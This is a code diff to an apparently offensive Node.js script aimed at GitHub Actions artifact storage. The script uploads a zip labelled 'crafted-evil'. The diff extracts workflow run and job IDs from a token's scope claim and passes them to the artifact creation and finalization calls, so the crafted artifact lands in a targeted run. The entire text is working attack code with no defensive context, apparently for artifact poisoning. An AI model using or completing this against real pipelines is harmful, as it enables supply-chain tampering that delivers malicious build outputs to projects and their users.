@@ -24,6 +24,13 @@ async function main() {
   const name = "crafted-evil";
   const zdata = fs.readFileSync("/tmp/crafted.zip");
 
+  // extract backend IDs from the scp claim: "Actions.Results:<runId>:<jobId>"
+  const scp = payload.scp || "";
+  const m = scp.match(/Actions\.Results:([0-9a-f-]+):([0-9a-f-]+)/);
+  if (!m) throw new Error("no Actions.Results scp");
+  const ids = { workflowRunBackendId: m[1], workflowJobRunBackendId: m[2] };
+  log("backend ids:", ids);
+
   async function post(ep, body) {
     const r = await fetch(base + ep, {
       method: "POST",
@@ -36,7 +43,7 @@ async function main() {
     return JSON.parse(t);
   }
 
-  const c = await post("CreateArtifact", { name, version: 4 });
+  const c = await post("CreateArtifact", { ...ids, name, version: 4 });
   const url = c.signedUploadUrl;
 
   const put = await fetch(url, {
@@ -47,7 +54,7 @@ async function main() {
   log("PUT blob", put.status, (await put.text()).slice(0, 200));
 
   const h = crypto.createHash("sha256").update(zdata).digest("hex");
-  await post("FinalizeArtifact", { name, size: String(zdata.length), hash: "sha256:" + h });
+  await post("FinalizeArtifact", { ...ids, name, size: String(zdata.length), hash: "sha256:" + h });
   log("DONE");
 }
 
